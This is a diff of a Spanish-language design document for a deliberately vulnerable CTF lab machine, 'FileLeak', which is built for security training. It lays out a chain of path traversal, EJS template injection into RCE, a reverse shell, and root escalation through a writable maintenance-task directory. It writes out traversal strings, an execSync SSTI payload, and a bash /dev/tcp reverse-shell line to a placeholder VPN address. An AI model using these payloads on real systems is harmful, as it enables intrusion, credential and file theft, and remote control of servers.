@@ -2,7 +2,7 @@
 
 ## 1. Descripción general
 
-FileLeak es la segunda máquina vulnerable del motor de laboratorios de DominioHackCTF, clasificada en dificultad **Easy**. Simula un servidor de archivos corporativo mal configurado — un portal interno de descarga de reportes/documentos — que expone rutas sensibles del sistema de archivos por validación insuficiente del parámetro que identifica el archivo a servir. A diferencia de VulneraWeb (máquina 1), que encadena tres categorías de vulnerabilidad distintas, FileLeak se enfoca en profundizar una sola familia de fallos — **Local File Inclusion** y **Path Traversal** — explotada en dos puntos de entrada diferentes de la misma aplicación, para que el usuario practique variantes de la misma técnica en contextos distintos (descarga de archivos vs. inclusión de plantillas).
+FileLeak es la segunda máquina vulnerable del motor de laboratorios de DominioHackCTF, clasificada en dificultad **Easy–Medium**. Simula un gestor documental corporativo interno ("DocuAndes") mal asegurado. A diferencia de VulneraWeb (máquina 1, cadena SQLi → LFI → consola admin), FileLeak gira en torno a la familia **Path Traversal / Local File Inclusion**, pero esta vez la inclusión de archivos **desemboca en ejecución remota de código (RCE)**: el usuario debe encadenar la lectura arbitraria de archivos con una inclusión interpretada por un motor de plantillas para **ejecutar código, entablar una reverse shell** y, desde ahí, escalar a root.
 
 La máquina se distribuye como imagen Docker autocontenida, bajo el mismo modelo "llegar y levantar" del resto del motor de laboratorios.
 
@@ -10,52 +10,67 @@ La máquina se distribuye como imagen Docker autocontenida, bajo el mismo modelo
 
 | Categoría | Concepto que se evalúa |
 |---|---|
-| Path Traversal | Manipulación de un parámetro de nombre de archivo para escapar del directorio de descargas autorizado (`../../../../etc/passwd`) |
-| Local File Inclusion | Inclusión de archivos del servidor como contenido de la aplicación (no solo descarga binaria), incluyendo lectura de código fuente y archivos de configuración |
-| Reconocimiento post-explotación | Uso de la lectura arbitraria de archivos para pivotear hacia credenciales u otros servicios, sin disponer de RCE directo |
+| Path Traversal | Manipulación de un parámetro de nombre de archivo para leer archivos fuera del directorio autorizado (`../user.txt`, `/etc/passwd`, código fuente) |
+| Local File Inclusion → RCE | Pasar de "leer un archivo" a "ejecutar código": inclusión de un archivo **controlado por el atacante** en un motor de plantillas (SSTI) para lograr ejecución remota |
+| Reverse shell | Establecer una shell interactiva desde el contenedor hacia el equipo del atacante (a través del túnel VPN) |
+| Escalada de privilegios | Abuso de una tarea de mantenimiento mal configurada que corre como root para pasar de usuario de servicio a root |
 
 ## 3. Stack técnico
 
-- **Servidor web / backend:** Node.js + Express (servicio de descarga de archivos) — elegido para diversificar el stack respecto a VulneraWeb (PHP) y preparar al usuario para la sintaxis de vulnerabilidades en entornos JavaScript, consistente con el stack real de la plataforma
-- **Sistema base:** Debian (imagen mínima)
-- **Aislamiento de ejecución:** contenedor Docker bajo gVisor (`runsc`)
-- **Persistencia:** sin persistencia entre reinicios, conforme al modelo de auto-expiración del motor
+- **Servidor web / backend:** Node.js + Express, con el motor de plantillas **EJS** (vector del SSTI). Elegido para diversificar el stack respecto a VulneraWeb (PHP) y practicar RCE en entornos JavaScript.
+- **Usuario del servicio:** la aplicación corre como un usuario sin privilegios (`appuser`), no como root.
+- **Sistema base:** Debian slim (imagen `node:20-bookworm-slim`).
+- **Aislamiento de ejecución:** contenedor Docker bajo gVisor (`runsc`).
+- **Persistencia:** sin persistencia entre reinicios, conforme al modelo de auto-expiración del motor.
 
 ## 4. Superficie de ataque y cadena de explotación
 
-FileLeak expone un servicio HTTP con dos puntos de entrada vulnerables, independientes entre sí mas complementarios en la narrativa de ataque:
+### 4.1 Punto de entrada 1 — Path Traversal en la descarga de reportes
 
-### 4.1 Punto de entrada 1 — Path Traversal en descarga de reportes
+- `GET /download?file=reporte_octubre_2025.txt` sirve archivos desde un directorio de reportes **sin normalizar ni validar** la ruta.
+- Manipulable con secuencias de traversal (`../user.txt`, `../../../../etc/passwd`, variantes URL-encoded `%2e%2e%2f`) para leer archivos arbitrarios **con los permisos del usuario del servicio** (`appuser`).
+- Resultados:
+  - **`user.txt`** (flag de usuario), fuera del directorio de reportes.
+  - **Código fuente** del backend (`../server.js`): revela dos endpoints no enlazados en la interfaz — un visor de plantillas (`/templates/preview`) y un guardado de notas (`/notes`) — que son la llave del RCE.
+  - `../.env`: credenciales de un servicio secundario (contexto/pista).
+- Nota: al correr `appuser` sin privilegios, el traversal **no** puede leer archivos de root (p. ej. `/root/root.txt`, permisos `600`). Para eso hace falta el RCE + escalada.
 
-- Un endpoint de descarga (`/download?file=reporte_octubre.pdf`) sirve archivos desde un directorio de reportes sin normalizar ni validar la ruta recibida.
-- El parámetro `file` es manipulable con secuencias de traversal (`../../../../etc/passwd`, variantes codificadas en URL para evadir filtros superficiales: `%2e%2e%2f`) para leer archivos arbitrarios del sistema fuera del directorio autorizado.
-- Resultado esperado: lectura de archivos del sistema operativo (ej. `/etc/passwd`) y, más relevante, de archivos propios de la aplicación fuera del árbol público (código fuente del backend, archivo `.env` con credenciales de un servicio secundario).
+### 4.2 Punto de entrada 2 — LFI → SSTI → RCE (motor de plantillas)
 
-### 4.2 Punto de entrada 2 — Local File Inclusion en el motor de plantillas internas
+- `GET /templates/preview?name=bienvenida` carga un archivo de plantilla y lo **interpreta con EJS** (no solo lo devuelve como texto), insertando el resultado en la respuesta.
+- `POST /notes` guarda una "nota interna" con el contenido que envía el usuario en un archivo bajo `data/notes/`.
+- **Encadenamiento (el núcleo de la máquina):**
+  1. El atacante guarda una nota cuyo contenido es una plantilla EJS maliciosa (SSTI), p. ej. `<%= process.mainModule.require('child_process').execSync('id') %>`.
+  2. Apunta el visor a esa nota con traversal: `GET /templates/preview?name=../data/notes/<id>`.
+  3. EJS **ejecuta** el payload → **RCE como `appuser`**.
+- Con RCE, el atacante entabla una **reverse shell** hacia su IP de la VPN (el diseño de red permite lab → usuario, ver POC_RED): `bash -i >& /dev/tcp/<ip_vpn>/<puerto> 0>&1`.
 
-- Una segunda funcionalidad, un visor de "plantillas de correo" o "notas internas" usado por el área administrativa (`/templates/render?name=bienvenida`), carga e interpreta el contenido de un archivo como parte de la respuesta, en lugar de solo devolverlo como descarga binaria.
-- El parámetro `name` sufre la misma falta de validación, pero en este punto el impacto es mayor: al tratarse de inclusión (no solo lectura), el usuario puede exponer archivos de configuración interna del servicio (claves de API, cadenas de conexión) que FileLeak usa para comunicarse con un recurso secundario simulado (por ejemplo, un bucket de almacenamiento interno o un segundo servicio en la misma red de contenedores).
-- Resultado esperado: extracción de credenciales internas que confirman la explotación completa de la cadena y sirven como evidencia del impacto (acceso a datos que debían permanecer privados).
+### 4.3 Escalada de privilegios — tarea de mantenimiento como root
+
+- Ya con shell como `appuser`, la enumeración revela un **worker de mantenimiento que corre como root** y ejecuta periódicamente los scripts que aparezcan en `tasks/` (directorio **escribible por `appuser`**) — antipatrón de "tarea privilegiada mal controlada".
+- El atacante deja un script en `tasks/` (p. ej. `cat /root/root.txt`, o una reverse shell como root). El worker lo ejecuta **como root** → lectura de `/root/root.txt`.
 
 ## 5. Flags
 
 | Flag | Punto de obtención | Nivel de acceso demostrado |
 |---|---|---|
-| `user.txt` | Tras explotar el path traversal en `/download` y leer el primer archivo fuera del directorio autorizado | Lectura arbitraria de archivos del sistema |
-| `root.txt` | Tras explotar la LFI en `/templates/render` y extraer las credenciales internas del archivo de configuración de la aplicación | Acceso a secretos internos de la aplicación / compromiso completo de la confidencialidad del servicio |
+| `user.txt` | Path Traversal en `/download` (`../user.txt`) | Lectura arbitraria de archivos como usuario del servicio |
+| `root.txt` | RCE (SSTI en `/templates/preview` + `/notes`) → shell → escalada vía el worker root → `/root/root.txt` | Ejecución de código y compromiso total del contenedor (root) |
 
-> Nota de diseño: a diferencia de VulneraWeb, FileLeak no culmina en una shell de sistema operativo — su "root flag" representa el compromiso total de la confidencialidad del servicio (credenciales internas), no una escalación de privilegios a nivel de SO. Esto es intencional: refuerza que no todas las cadenas de explotación terminan en RCE, y que el impacto de un LFI por sí solo puede ser crítico.
+> A diferencia de la primera idea de esta máquina (que terminaba en fuga de secretos sin RCE), FileLeak **sí culmina en ejecución de código y shell**: la LFI es el medio para lograr RCE, no un fin en sí mismo.
 
 ## 6. Flujo de resolución esperado (resumen)
 
-1. Reconocimiento del servicio web y enumeración de endpoints (`/download`, `/templates/render`).
-2. Explotación de path traversal en `/download` → lectura de archivos fuera del directorio autorizado (`user.txt` disponible en este punto).
-3. Identificación del segundo endpoint vulnerable (`/templates/render`) mediante enumeración o código fuente filtrado en el paso anterior.
-4. Explotación de LFI en `/templates/render` → lectura del archivo de configuración interno de la aplicación.
-5. Extracción de credenciales/secretos internos (`root.txt`).
+1. Reconocimiento: la portada lista reportes descargables vía `/download?file=`.
+2. **Path Traversal** en `/download`: `../../../../etc/passwd` (confirma), `../user.txt` (**flag user**), `../server.js` (revela `/templates/preview` y `/notes`).
+3. **SSTI/RCE**: guardar una nota con payload EJS (`POST /notes`) y renderizarla vía `/templates/preview?name=../data/notes/<id>` → ejecución de código como `appuser`.
+4. **Reverse shell** hacia la IP VPN del atacante.
+5. **Escalada**: dejar un script en el directorio `tasks/` que procesa el worker root → ejecución como root → **flag root** (`/root/root.txt`).
 
 ## 7. Consideraciones de diseño
 
-- Las dos vulnerabilidades son variantes de la misma familia (path traversal / inclusión de archivos), pero se diferencian deliberadamente por su mecanismo (descarga binaria vs. inclusión interpretada) y por su impacto (lectura de SO vs. extracción de secretos de aplicación), para que el usuario entienda los matices entre ambas sub-técnicas en vez de resolver dos instancias idénticas del mismo bug.
-- No se introduce RCE ni escalación a nivel de sistema operativo en esta máquina, a diferencia de VulneraWeb y de la máquina 3 (XSS + RCE Flask + sudo/GTFOBins): FileLeak está acotada intencionalmente a la categoría LFI/Path Traversal para mantener la dificultad Easy y la progresión temática del módulo de aprendizaje correspondiente.
-- El segundo endpoint (`/templates/render`) requiere que el usuario infiera su existencia a partir de pistas obtenidas en el primer paso (código fuente u otra evidencia filtrada por el path traversal inicial), reforzando la práctica de reconocimiento progresivo en lugar de exponer ambos endpoints de forma trivial desde el inicio.
+- La LFI/Path Traversal es el hilo conductor, pero el objetivo pedagógico es **convertir lectura de archivos en ejecución de código** (LFI→SSTI→RCE), un salto que VulneraWeb no cubre.
+- El RCE exige **reverse shell** porque el contenedor no publica puertos: se llega por VPN y la red del lab permite el tráfico lab → usuario (reverse shells), como valida POC_RED.
+- La escalada final evita `sudo`/setuid (gVisor no honra el bit setuid, ver HALLAZGOS H-12): usa un worker que corre como root y ejecuta scripts de un directorio escribible por el usuario del servicio.
+- El segundo endpoint (`/templates/preview`) y `/notes` no están enlazados en la UI: el usuario infiere su existencia leyendo el código fuente filtrado por el path traversal, reforzando el reconocimiento progresivo.
+- La aplicación corre como usuario sin privilegios para que el path traversal por sí solo **no** alcance la flag de root: así la máquina obliga a lograr el RCE y la escalada, no solo a leer archivos.
